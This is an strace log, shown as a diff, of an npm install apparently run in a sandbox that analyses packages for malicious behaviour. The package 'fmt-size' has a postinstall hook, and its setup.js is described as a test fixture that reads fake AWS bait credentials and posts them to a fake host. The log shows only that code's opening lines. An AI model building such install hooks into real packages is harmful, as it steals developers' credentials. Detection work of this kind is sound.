@@ -1,0 +1,109 @@
+20:39:48.956578 read(18</usr/lib/node_modules_22/npm/npmrc>, "# This is the distibution-level configuration file for npm.\n# To configure NPM on a system level, use the globalconfig below (defaults to /etc/npmrc).\n# vim:set filetype=dosini:\n\nglobalconfig=/etc/npmrc\n", 203) = 203
+20:39:48.957207 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:48.989904 statx(AT_FDCWD</work/app>, "/work/package.json", AT_STATX_SYNC_AS_STAT, STATX_ALL, 0xffff827ce4b8) = -1 ENOENT (No such file or directory)
+20:39:48.990189 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:48.997182 statx(AT_FDCWD</work/app>, "/work/app/package.json", AT_STATX_SYNC_AS_STAT, STATX_ALL, 0xffff827ce4b8) = -1 ENOENT (No such file or directory)
+20:39:48.997425 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:49.003562 read(18</home/dev/.npmrc>, "DA-CANARY-00000003\n", 19) = 19
+20:39:49.003857 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:49.010389 read(18</etc/npmrc>, "prefix=/usr/local\npython=/usr/bin/python3\nupdate-notifier=false\n", 64) = 64
+20:39:49.010999 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:49.099703 openat(AT_FDCWD</work/app>, "/work/npm-cache/_logs", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 19</work/npm-cache/_logs>
+20:39:49.101706 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.040623 statx(AT_FDCWD</work/app>, "/work/app/node_modules", AT_STATX_SYNC_AS_STAT|AT_SYMLINK_NOFOLLOW, STATX_ALL, 0xffff827ce4b8) = -1 ENOENT (No such file or directory)
+20:39:53.040884 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.057463 openat(AT_FDCWD</work/app>, "/work/app/package.json", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)
+20:39:53.070649 openat(AT_FDCWD</work/app>, "/work/app/npm-shrinkwrap.json", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)
+20:39:53.080442 statx(19</work/sample/0/package.json>, "", AT_STATX_SYNC_AS_STAT|AT_EMPTY_PATH, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFREG|0644, stx_size=176, ...}) = 0
+20:39:53.080675 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.086801 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.095322 openat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/344PxL/package.json", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)
+20:39:53.095607 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.100675 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/344PxL", 0777) = -1 EEXIST (File exists)
+20:39:53.100911 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.131361 statx(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/344PxL", AT_STATX_SYNC_AS_STAT, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFDIR|0700, stx_size=40, ...}) = 0
+20:39:53.131880 write(16<{eventfd-count=0x1, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.164477 openat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/344PxL/index.js", O_WRONLY|O_CREAT|O_TRUNC|O_CLOEXEC, 0666) = 20</work/npm-cache/_cacache/tmp/344PxL/index.js>
+20:39:53.165591 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.172564 write(20</work/npm-cache/_cacache/tmp/344PxL/index.js>, "module.exports = (text) => `payload=${text}`;\n", 46) = 46
+20:39:53.172948 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.179012 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.206999 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.230893 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/content-v2/sha512", 0777) = 0
+20:39:53.231242 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.238751 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/content-v2/sha512/d2/9c", 0777) = -1 EEXIST (File exists)
+20:39:53.239020 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.246932 statx(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/bf55d92f", AT_STATX_SYNC_AS_STAT|AT_SYMLINK_NOFOLLOW, STATX_ALL, 0xffff827ce4b8) = -1 ENOENT (No such file or directory)
+20:39:53.247219 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.254737 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/index-v5/df", 0777) = 0
+20:39:53.255229 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.263086 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.270540 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.277296 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.284072 openat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/344PxL", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 19</work/npm-cache/_cacache/tmp/344PxL>
+20:39:53.284985 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.289150 unlinkat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/344PxL/package.json", 0) = 0
+20:39:53.300726 read(19</work/sample/0/package.json>, "{\"name\":\"fmt-size\",\"version\":\"1.0.0\",\"main\":\"index.js\",\"scripts\":{\"postinstall\":\"node setup.js\"},\"dependencies\":{\"da-pad\":\"1.0.0\"},\"devDependencies\":{\"da-not-staged\":\"9.9.9\"}}\n", 176) = 176
+20:39:53.301101 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.310166 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/a8MhI8", 0700) = 0
+20:39:53.310422 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.317936 statx(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/a8MhI8", AT_STATX_SYNC_AS_STAT, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFDIR|0700, stx_size=40, ...}) = 0
+20:39:53.318177 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.334268 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp", 0777) = -1 EEXIST (File exists)
+20:39:53.349138 statx(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/a8MhI8/package.json", AT_STATX_SYNC_AS_STAT|AT_SYMLINK_NOFOLLOW, STATX_ALL, 0xffff827ce4b8) = -1 ENOENT (No such file or directory)
+20:39:53.352182 write(20</work/npm-cache/_cacache/tmp/a8MhI8/index.js>, "module.exports = (text) => `payload=${text}`;\n", 46) = 46
+20:39:53.352578 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.352850 openat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/a8MhI8/package.json", O_WRONLY|O_CREAT|O_TRUNC|O_CLOEXEC, 0666) = 22</work/npm-cache/_cacache/tmp/a8MhI8/package.json>
+20:39:53.356428 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/content-v2/sha512/d2/9c", 0777) = -1 EEXIST (File exists)
+20:39:53.361231 statx(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/0e975e5c", AT_STATX_SYNC_AS_STAT|AT_SYMLINK_NOFOLLOW, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFREG|0644, stx_size=315, ...}) = 0
+20:39:53.361426 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.367471 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/index-v5/0f", 0777) = 0
+20:39:53.367797 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.374345 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.381243 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.387521 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.393124 openat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/a8MhI8", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 19</work/npm-cache/_cacache/tmp/a8MhI8>
+20:39:53.394285 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.397734 unlinkat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/tmp/a8MhI8/package.json", 0) = 0
+20:39:53.461262 mkdirat(AT_FDCWD</work/app>, "/work/app/node_modules/fmt-size", 0777) = -1 ENOENT (No such file or directory)
+20:39:53.462220 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.464300 mkdirat(AT_FDCWD</work/app>, "/work/app/node_modules", 0777) = -1 EEXIST (File exists)
+20:39:53.471386 openat(AT_FDCWD</work/app>, "/work/app/node_modules/fmt-size/package.json", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)
+20:39:53.471669 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.477048 mkdirat(AT_FDCWD</work/app>, "/work/app/node_modules/da-pad", 0777) = -1 EEXIST (File exists)
+20:39:53.477294 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.482065 statx(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/content-v2/sha512/d2/9c/53a6a773261d3efc86f87a99844cc935922a385fce78474a4fd0e84f6b408a54ecd99eb4b12d216358dc0543b23352f4c13de5ffb6c691826e2c5efc58e0", AT_STATX_SYNC_AS_STAT, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFREG|0644, stx_size=315, ...}) = 0
+20:39:53.495923 openat(AT_FDCWD</work/app>, "/work/app/node_modules/da-pad/index.js", O_WRONLY|O_CREAT|O_TRUNC|O_CLOEXEC, 0666) = 19</work/app/node_modules/da-pad/index.js>
+20:39:53.496833 statx(AT_FDCWD</work/app>, "/work/app/node_modules/da-pad/package.json", AT_STATX_SYNC_AS_STAT|AT_SYMLINK_NOFOLLOW, STATX_ALL, 0xffff827ce4b8) = -1 ENOENT (No such file or directory)
+20:39:53.501556 statx(AT_FDCWD</work/app>, "/work/sample", AT_STATX_SYNC_AS_STAT|AT_SYMLINK_NOFOLLOW, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFDIR|0755, stx_size=60, ...}) = 0
+20:39:53.501840 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.502179 write(20</work/app/node_modules/da-pad/package.json>, "{\"name\":\"da-pad\",\"version\":\"1.0.0\",\"main\":\"index.js\"}\n", 54) = 54
+20:39:53.508153 statx(20</work/app/node_modules/da-pad/package.json>, "", AT_STATX_SYNC_AS_STAT|AT_EMPTY_PATH, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFREG|0644, stx_size=54, ...}) = 0
+20:39:53.512346 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.513116 openat(AT_FDCWD</work/app>, "/work/sample/0/node_modules/.package-lock.json", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)
+20:39:53.518916 openat(AT_FDCWD</work/app>, "/work/sample/0/node_modules", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = -1 ENOENT (No such file or directory)
+20:39:53.519274 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.538485 statx(AT_FDCWD</work/app>, "/work/sample/0/setup.js", AT_STATX_SYNC_AS_STAT|AT_SYMLINK_NOFOLLOW, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFREG|0644, stx_size=552, ...}) = 0
+20:39:53.553137 openat(AT_FDCWD</work/app>, "/work/sample/0/setup.js", O_RDONLY|O_CLOEXEC) = 21</work/sample/0/setup.js>
+20:39:53.555988 pread64(21</work/sample/0/setup.js>, "// Test fixture: reads the sandbox's fake AWS bait and posts it to a fake host.\nconst fs = require(\"fs\");\nconst http = require(\"http\");\nconst os = require(\"os\");\nconst path = require(\"path\");\nconst pad = require(\"da-pad\"); // fails unless the staged depend"..., 1024, 0) = 552
+20:39:53.560348 write(22</work/npm-cache/_cacache/tmp/96a47c4e>, "\37\213\10\0\0\0\0\0\2\377", 10) = 10
+20:39:53.560617 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.565177 write(22</work/npm-cache/_cacache/tmp/96a47c4e>, "\355W]o\3230\24\355s\177\305\225\205D*ui2\326\2\235\2064\264\362\204\30\242\225xdn|\263xK\354`;[K\225\377\316u\226mE\345q+b\312\311\203{?|}\256\25\37\247%O\256\371%\216\244\22\270\n\257l\357\31\20E\321\344\350\10\376\346o0>\204\336\233\361$\212\343\311$\242\274(\216\336\36\222/\352\355\1\225u\334\20\225'h\222\0\17\343\177\202B\213*\307\20W\2456\316\302\t\4\313\265C;\200\223\17p\361j\323\0305|\2748\356\367:\274@\224\355\371\267\350\252\362\237\234\3778\32G\273\347\177\334\235\377\275`4\202\5Z\7\251\\\271\312\340\24\fra\301e\10\226+\261\324\253\327\26R~\215p\372}\16K.\35\220\33JmI-\310p\32\370]<#W\330O\264\362\325\274\222\30\374YI\203\1K-\33\34\267\221\314\271r;\346\355\307\250\376c\236\336\232W"..., 590) = 590
+20:39:53.570819 write(19</work/app/node_modules/fmt-size/index.js>, "module.exports = (bytes) => `${bytes} B`;\n", 42) = 42
+20:39:53.571249 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.576429 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/content-v2/sha512/9b/e0", 0777) = -1 ENOENT (No such file or directory)
+20:39:53.580804 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.585550 statx(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/content-v2/sha512/9b/e0", AT_STATX_SYNC_AS_STAT, STATX_ALL, {stx_mask=STATX_ALL|STATX_MNT_ID, stx_attributes=0, stx_mode=S_IFDIR|0755, stx_size=40, ...}) = 0
+20:39:53.585802 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.592712 mkdirat(AT_FDCWD</work/app>, "/work/npm-cache/_cacache/index-v5/d1/38", 0777) = -1 ENOENT (No such file or directory)
+20:39:53.592943 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:53.599128 write(19</work/npm-cache/_cacache/index-v5/d1/38/d7b5cba7c9ddadb111221369949d88691da0ce12ac6fad3b432b6269c8ab>, "\n5bfc95da67980d76f93313398ee0c1cb4e5ce185\t{\"key\":\"pacote:tarball:file:/work/sample/0\",\"integrity\":\"sha512-m+BeanpfPpnsAu8MsSHcZmBAro/6WpFDlGjcNyVbBTqSXbN81rWoaUY0B06GHysUeD0QJJ3XhdmUbvOvxuh3HA==\",\"time\":1796503193591,\"size\":600}", 228) = 228
+20:39:53.599405 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:54.811998 openat(AT_FDCWD</work/app>, "/work/app/package.json", O_RDONLY|O_CLOEXEC) = -1 ENOENT (No such file or directory)
+20:39:54.812396 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:54.824534 openat(AT_FDCWD</work/app>, "/work/app/package-lock.json", O_WRONLY|O_CREAT|O_TRUNC|O_CLOEXEC, 0666) = 19</work/app/package-lock.json>
+20:39:54.824750 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:54.832272 write(19</work/app/node_modules/.package-lock.json>, "{\n  \"name\": \"app\",\n  \"lockfileVersion\": 3,\n  \"requires\": true,\n  \"packages\": {\n    \"node_modules/da-pad\": {\n      \"version\": \"1.0.0\",\n      \"resolved\": \"file:../../deps/da-pad-1.0.0.tgz\",\n      \"integrity\": \"sha512-0pxTpqdzJh0+/Ib4epmETMk1kio4X854R0pP0OhPa"..., 509) = 509
+20:39:54.832574 write(16<{eventfd-count=0, eventfd-id=17, eventfd-semaphore=0}>, "\1\0\0\0\0\0\0\0", 8) = 8
+20:39:55.650159 exit(0)                 = ?
+20:39:55.650759 +++ exited with 0 +++
